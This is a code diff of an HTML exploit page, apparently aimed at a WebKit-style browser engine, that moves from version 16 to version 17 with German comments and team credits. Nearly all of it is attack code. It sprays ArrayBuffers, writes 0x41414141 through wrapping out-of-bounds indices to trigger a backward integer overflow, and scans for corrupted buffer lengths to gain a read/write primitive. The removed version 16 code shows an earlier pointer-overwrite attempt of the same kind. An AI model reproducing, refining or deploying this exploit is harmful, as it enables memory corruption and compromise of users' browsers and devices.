@@ -3,21 +3,46 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>KernelKatio Exploit Trigger v16.0 (Pointer Hijack)</title>
+    <title>KernelKatio Exploit v17.0 (Bmalloc Aligned)</title>
     <style>
         body { background-color: #000; color: #0f0; font-family: monospace; padding: 20px; margin: 0; display: flex; flex-direction: column; min-height: 100vh; }
         #status { margin-top: 10px; font-size: 1.2em; color: #ff0; }
         #log { border: 1px solid #00ff00; padding: 10px; min-height: 300px; white-space: pre-wrap; font-size: 12px; flex-grow: 1; }
         .highlight { color: #f00; font-weight: bold; }
-        #credits { margin-top: 20px; text-align: center; color: #888; font-size: 14px; border-top: 1px dashed #333; padding-top: 10px; padding-bottom: 20px; }
-        #credits span { color: #f0f; font-weight: bold; }
+        
+        /* Team-Credit Bereich */
+        #credits {
+            margin-top: 20px;
+            text-align: center;
+            color: #888;
+            font-size: 14px;
+            border-top: 1px dashed #333;
+            padding-top: 10px;
+            padding-bottom: 20px;
+        }
+        #credits span {
+            color: #f0f;
+            font-weight: bold;
+        }
     </style>
+    <!-- 
+        ==================================================
+        SPECIAL THANKS TO:
+        - Dr. Senior (For the Kernel/Offset research)
+        - BreadJS (For the incredible Heap Walk tool)
+        - The whole KernelKatio Team
+        ================================================== 
+    -->
 </head>
 <body onload="init()">
-    <h1 style="color: #f00;">KernelKatio Exploit Trigger v16.0</h1>
+    <h1 style="color: #f00;">KernelKatio Exploit v17.0</h1>
     <div id="status">Status: Initialization...</div>
     <div id="log">System Log initialized...</div>
-    <div id="credits">❤️ Built by <span>KernelKatio</span> | Special thanks to <span>Dr. Senior</span> & <span>BreadJS</span> ❤️</div>
+
+    <!-- Sichtbarer Credit mit Herz -->
+    <div id="credits">
+        ❤️ Built by <span>KernelKatio</span> | Special thanks to <span>Dr. Senior</span> & <span>BreadJS</span> ❤️
+    </div>
 
     <script>
         const logBox = document.getElementById("log");
@@ -35,71 +60,52 @@
         }
 
         function init() {
-            statusEl.textContent = `Status: Pointer Hijack v16.0`;
-            uiLog(`--- TARGETED POINTER HIJACK v16.0 ---`);
+            // Loggt die Credits direkt in die Konsole
+            console.log("%c🚀 CREDITS: KernelKatio, Dr. Senior, BreadJS 🚀", "color: #f0f; font-size: 16px; font-weight: bold;");
+            
+            const urlParams = new URLSearchParams(window.location.search);
+            const sizeParam = urlParams.get('size');
+            const TARGET_SIZE = sizeParam ? parseInt(sizeParam) : 704; 
+            
+            statusEl.textContent = `Status: Testing Size: ${TARGET_SIZE}`;
+            uiLog(`--- BMALLOC ALIGNED v17.0 (Size: ${TARGET_SIZE}) ---`);
 
             try {
-                // 1. Wir erstellen Opfer-Arrays (Float64Array) und einen Spray
-                let victims = [];
-                for (let i = 0; i < 1000; i++) {
-                    victims.push(new Float64Array(16)); 
+                let spray = [];
+                for (let i = 0; i < 2000; i++) {
+                    spray.push(new ArrayBuffer(TARGET_SIZE));
                 }
-                uiLog(`Phase 1: Sprayed 1000 Float64Arrays.`);
+                uiLog(`Sprayed 2000 ArrayBuffers of ${TARGET_SIZE} bytes.`);
 
-                // 2. Der verwundbare Buffer
-                let vulnBuffer = new ArrayBuffer(256);
+                let vulnBuffer = new ArrayBuffer(TARGET_SIZE);
                 let vulnView32 = new Uint32Array(vulnBuffer);
                 
-                uiLog("Phase 2: Overwriting pointers at specific offsets (-4, -20, -32, -72)...");
+                uiLog("Triggering backward Integer Overflow...");
 
-                // Diese Offsets kommen direkt aus BreadJS' Heap Dump
-                // Umgerechnet in Uint32Array-Elemente (Offset / 4)
-                let targets = [
-                    { bytes: -4, elem: 1 },
-                    { bytes: -20, elem: 5 },
-                    { bytes: -32, elem: 8 },
-                    { bytes: -72, elem: 18 }
-                ];
-
-                for (let i = 0; i < targets.length; i++) {
-                    let hugeIndex = 0xFFFFFFFF - (targets[i].elem - 1);
+                for (let offset = 1; offset <= 1024; offset++) {
+                    let hugeIndex = 0xFFFFFFFF - (offset - 1);
                     try {
-                        // Wir überschreiben mit einem ungültigen Pointer
                         vulnView32[hugeIndex] = 0x41414141; 
-                        uiLog(`Wrote 0x41414141 at offset ${targets[i].bytes} bytes.`);
                     } catch (e) {
-                        uiLog(`Write failed at ${targets[i].bytes}: ${e.message}`, true);
-                    }
-                }
-
-                uiLog("Phase 3: Forcing usage of corrupted pointers...", true);
-                
-                // 3. Wir zwingen die Engine, auf die Opfer-Arrays zuzugreifen
-                let crashTriggered = false;
-                for (let i = 0; i < victims.length; i++) {
-                    try {
-                        // Zugriff auf das Array. Wenn der Header korrupt ist, crasht es hier.
-                        let val = victims[i][0]; 
-                    } catch (e) {
-                        uiLog(`Crash/Error triggered at array ${i}: ${e.message}`, true);
-                        crashTriggered = true;
                         break;
                     }
-                }
-
-                if (!crashTriggered) {
-                    // Erzwinge GC für die Pointer
-                    for (let i = 0; i < 5; i++) {
-                        let temp = new ArrayBuffer(1024 * 1024);
+                    
+                    // Check for length corruption in sprayed buffers
+                    for (let i = 0; i < spray.length; i++) {
+                        if (spray[i].byteLength !== TARGET_SIZE) {
+                            uiLog(`!!! [LENGTH-CORRUPTED] !!!`, true);
+                            uiLog(`Hit at -${offset*4} bytes. Array ${i} length: ${spray[i].byteLength}`, true);
+                            statusEl.textContent = `Status: SUCCESS! R/W Primitive.`;
+                            return;
+                        }
                     }
-                    uiLog(`No immediate crash. Pointers might not be in the execution path.`, true);
-                    statusEl.textContent = `Status: Failed to trigger crash.`;
                 }
+                uiLog(`Sweep complete. No corruption.`, true);
+                statusEl.textContent = `Status: Failed at ${TARGET_SIZE}.`;
 
             } catch (e) {
-                const errMsg = (e && e.message) ? e.message : String(e);
-                uiLog(`CRITICAL ERROR (Possible Crash/Hit): ${errMsg}`, true);
-                statusEl.textContent = `Status: EXPLOIT FAILED (${errMsg})`;
+                uiLog(`CRITICAL ERROR: ${e.message}`, true);
+                statusEl.textContent = `Status: EXPLOIT FAILED`;
             }
         }
     </script>
